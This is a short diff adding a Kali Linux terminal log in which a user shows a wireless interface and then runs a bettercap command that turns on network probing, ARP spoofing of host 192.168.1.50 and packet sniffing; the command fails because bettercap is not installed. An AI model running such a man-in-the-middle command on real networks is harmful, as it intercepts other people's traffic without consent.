@@ -1,0 +1,19 @@
+┌──(thief180㉿kali)-[~]
+└─$ ip addr show wlan0
+5: wlan0: <BROADCAST,MULTICAST,UP,LOWER_UP> mtu 1500 qdisc noqueue state UP group default qlen 1000
+    link/ether 24:ec:99:b9:aa:58 brd ff:ff:ff:ff:ff:ff
+    inet 192.168.1.117/24 brd 192.168.1.255 scope global dynamic noprefixroute wlan0
+       valid_lft 3544sec preferred_lft 3544sec
+    inet6 2803:9810:1b35:c308:f31b:3734:b2ed:131e/64 scope global dynamic noprefixroute 
+       valid_lft 183sec preferred_lft 33sec
+    inet6 fd5c:9837:19dc:8:1ab6:7387:b230:e09a/64 scope global noprefixroute 
+       valid_lft forever preferred_lft forever
+    inet6 fe80::942b:66f:d7c9:2cf6/64 scope link noprefixroute 
+       valid_lft forever preferred_lft forever
+                                                                                                                                                                                                                                            
+┌──(thief180㉿kali)-[~]
+└─$ sudo bettercap -iface wlan0 -eval "net.probe on; net.recon on; set arp.spoof.targets 192.168.1.50; arp.spoof on; net.sniff on"
+sudo: bettercap: command not found
+                                                                                                                                                                                                                                            
+┌──(thief180㉿kali)-[~]
+└─$ 
